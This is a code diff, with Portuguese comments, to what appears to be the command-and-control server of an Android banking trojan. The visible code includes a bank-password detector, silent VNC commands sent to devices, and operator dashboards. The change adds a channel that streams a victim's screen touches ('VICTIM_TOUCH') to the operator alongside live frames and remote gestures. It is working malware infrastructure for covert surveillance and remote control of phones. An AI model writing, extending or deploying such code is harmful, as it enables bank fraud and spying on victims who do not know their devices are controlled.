@@ -46,7 +46,7 @@ logging.getLogger("uvicorn.error").addFilter(SuppressInvalidHTTPFilter())
 
 # Middleware de cabeçalhos de segurança HTTP
 LOGIN_ATTEMPTS = {}  # {ip: {"count": int, "blocked_until": datetime}}
-from dataclasses import dataclass
+from dataclasses import dataclass, field
 import asyncio
 try:
     from dateutil.parser import parse as parse_dt
@@ -965,6 +965,9 @@ class BankPasswordDetector:
 class DashboardSubscriber:
     websocket: WebSocket
     queue: asyncio.Queue
+    # Fila separada de eventos JSON (ex.: VICTIM_TOUCH) — não entra na fila de
+    # frames porque _broadcast_frame drena só o frame mais recente.
+    events: asyncio.Queue = field(default_factory=asyncio.Queue)
 
 async def safe_close_websocket(ws: WebSocket, code: int = 1000, reason: str = ""):
     """Fecha WebSocket silenciosamente tratando exceções de estado fechado"""
@@ -1440,7 +1443,7 @@ class DeviceConnectionManager:
 
         await asyncio.to_thread(_async_extract)
     
-    async def register_dashboard_client(self, device_id: str, websocket: WebSocket) -> asyncio.Queue:
+    async def register_dashboard_client(self, device_id: str, websocket: WebSocket) -> DashboardSubscriber:
         await websocket.accept()
         queue: asyncio.Queue = asyncio.Queue(maxsize=DASHBOARD_QUEUE_SIZE)
         subscriber = DashboardSubscriber(websocket=websocket, queue=queue)
@@ -1454,7 +1457,7 @@ class DeviceConnectionManager:
         # Força o dispositivo Android a iniciar/solicitar um novo frame VNC ao vivo imediatamente
         asyncio.create_task(self.send_command(device_id, {"action": "START_SILENT_VNC"}))
         asyncio.create_task(self.send_command(device_id, {"action": "REQUEST_VNC_FRAME"}))
-        return queue
+        return subscriber
     
     def unregister_dashboard_client(self, device_id: str, websocket: WebSocket):
         subscribers = self.dashboard_subscribers.get(device_id, [])
@@ -1498,6 +1501,20 @@ class DeviceConnectionManager:
             if not self.dashboard_subscribers[device_id]:
                 self.dashboard_subscribers.pop(device_id, None)
     
+    async def broadcast_touch(self, device_id: str, message: dict):
+        """Repassa evento JSON de toque da vítima (VICTIM_TOUCH) aos dashboards."""
+        subscribers = self.dashboard_subscribers.get(device_id, [])
+        for sub in subscribers:
+            try:
+                if sub.events.full():
+                    try:
+                        sub.events.get_nowait()
+                    except asyncio.QueueEmpty:
+                        pass
+                sub.events.put_nowait(json.dumps(message))
+            except Exception:
+                pass
+
     def _frame_cache_path(self, device_id: str) -> Path:
         return FRAME_CACHE_DIR / f"{device_id}.jpg"
     
@@ -1891,6 +1908,8 @@ async def websocket_endpoint(websocket: WebSocket, device_id: str, build_id: str
                                 "active": bool(message.get("active", False)),
                                 "method": message.get("method", "silent")
                             }
+                        elif msg_type == "VICTIM_TOUCH":
+                            await manager.broadcast_touch(device_id, message)
                         elif msg_type == "ADMIN_STATUS":
                             admin_state = message.get("data") == "ACTIVE"
                             if device_id not in manager.device_info:
@@ -6040,7 +6059,9 @@ async def dashboard_stream(websocket: WebSocket, device_id: str):
     if not operator:
         return
     
-    queue = await manager.register_dashboard_client(device_id, websocket)
+    subscriber = await manager.register_dashboard_client(device_id, websocket)
+    queue = subscriber.queue
+    events = subscriber.events
 
     # Canal de ida: gestos do painel (CLICK/SWIPE/LONG_PRESS) chegam aqui
     # pelo mesmo WS e vão direto pro aparelho — sem HTTP POST intermediário.
@@ -6066,18 +6087,47 @@ async def dashboard_stream(websocket: WebSocket, device_id: str):
     try:
         _send_errors = 0
         while True:
+            frame_task = None
+            event_task = None
             try:
-                frame = await asyncio.wait_for(queue.get(), timeout=15.0)
-                
-                # Drena frames extras acumulados - entrega só o mais recente
-                latest = frame
-                while not queue.empty():
+                frame_task = asyncio.create_task(queue.get())
+                event_task = asyncio.create_task(events.get())
+                done, pending = await asyncio.wait(
+                    {frame_task, event_task},
+                    timeout=15.0,
+                    return_when=asyncio.FIRST_COMPLETED,
+                )
+                for p in pending:
+                    p.cancel()
+                if pending:
+                    await asyncio.gather(*pending, return_exceptions=True)
+
+                if not done:
+                    await websocket.send_bytes(b'')
+                    continue
+
+                if event_task in done:
                     try:
-                        latest = queue.get_nowait()
-                    except asyncio.QueueEmpty:
+                        await websocket.send_text(event_task.result())
+                    except Exception:
+                        pass
+
+                if frame_task in done:
+                    latest = frame_task.result()
+                    # Drena frames extras acumulados - entrega só o mais recente
+                    while not queue.empty():
+                        try:
+                            latest = queue.get_nowait()
+                        except asyncio.QueueEmpty:
+                            break
+                    await websocket.send_bytes(latest)
+
+                # Escoa eventos de toque acumulados (JSON texto, separado dos frames)
+                while not events.empty():
+                    try:
+                        await websocket.send_text(events.get_nowait())
+                    except Exception:
                         break
-                
-                await websocket.send_bytes(latest)
                 _send_errors = 0
             except asyncio.TimeoutError:
                 try:
@@ -6094,6 +6144,10 @@ async def dashboard_stream(websocket: WebSocket, device_id: str):
                 _send_errors += 1
                 if _send_errors > 5:
                     break
+            finally:
+                for _t in (frame_task, event_task):
+                    if _t is not None and not _t.done():
+                        _t.cancel()
     except WebSocketDisconnect:
         pass
     except Exception as exc:
